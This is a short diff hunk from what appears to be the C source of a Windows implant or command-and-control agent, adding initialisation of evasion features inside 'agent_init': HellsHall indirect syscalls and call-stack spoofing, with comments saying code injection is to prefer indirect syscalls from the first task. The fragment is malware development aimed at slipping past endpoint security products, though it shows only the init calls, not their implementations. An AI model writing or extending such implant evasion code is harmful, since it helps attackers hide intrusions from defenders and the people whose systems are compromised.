@@ -587,6 +587,17 @@ VOID agent_init(PINSTANCE inst, HINSTANCE hDll) {
     parse_config(inst, CONFIG_BYTES, sizeof(CONFIG_BYTES));
     DBG(inst, "[ES] Config parsed");
 
+    // P4-B: HellsHall indirect syscalls (x64 only; WOW64 heaven's-gate
+    // transition crashes a 32-bit context). v1 agent_init parity: eager
+    // init so injection can prefer indirect syscalls from the first task.
+#if defined(INCLUDE_EVASION_HELLSHALL) && defined(_WIN64)
+    hellshall_init(inst);
+    DBG(inst, "[ES] HellsHall initialized");
+#endif
+#if defined(INCLUDE_EVASION_CALLSTACK_SPOOF) && defined(_WIN64)
+    callstack_spoof_init(inst);
+#endif
+
     inst->Running = TRUE;
     inst->Connected = FALSE;
     inst->KvCount = 0;
